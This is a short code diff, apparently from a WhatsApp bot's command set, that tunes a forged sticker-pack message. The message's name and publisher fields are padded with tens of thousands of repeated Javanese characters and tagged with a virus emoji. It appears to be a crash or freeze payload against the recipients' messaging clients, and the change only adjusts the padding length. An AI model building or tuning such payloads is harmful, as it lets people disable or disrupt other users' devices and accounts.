@@ -40,7 +40,7 @@ const FUNCTION_COMMANDS = {
         const msgPayload = {
           stickerPackMessage: {
             stickerPackId: "bcdf1b38-4ea9-4f3e-b6db-e428e4a581e5",
-            name: "🦠⃟꙰ReymonNotDev😨" + "ꦾ".repeat(80000),
+            name: "🦠⃟꙰ReymonNotDev😨" + "ꦾ".repeat(40000),
             publisher: "ꦽ".repeat(20000),
             stickers: [], fileLength: 12260,
             fileSha256: "G5M3Ag3QK5o2zw6nNL6BNDZaIybdkAEGAaDZCWfImmI=",
